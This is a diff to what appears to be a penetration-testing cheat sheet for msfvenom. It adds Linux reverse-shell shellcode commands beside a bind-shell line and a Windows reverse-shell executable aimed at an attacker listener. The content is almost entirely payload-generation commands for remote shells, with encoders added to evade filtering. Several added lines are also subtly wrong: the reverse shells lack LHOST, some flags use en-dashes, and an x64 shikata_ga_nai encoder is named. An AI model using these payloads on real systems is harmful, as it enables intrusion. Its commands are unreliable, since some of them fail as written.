@@ -19,7 +19,9 @@ Windows binary:
 * Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o revShell-winx86_pXXXX.exe`**
 
 Linux C:
-* msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai
+* x86 bind tcp: msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c -b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai
+* x86 reverse tcp: msfvenom -p linux/x86/shell_reverse_tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai
+* x64 reverse tcp: msfvenom -p linux/x64/shell_reverse_tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x64/shikata_ga_nai
 
 ## Other MSFVenom options?
 There’s plenty of other options to sink your teeth into, but they’re out of the scope for this article — Here’s a little list of the most common you’ll probably use that haven’t been covered already:
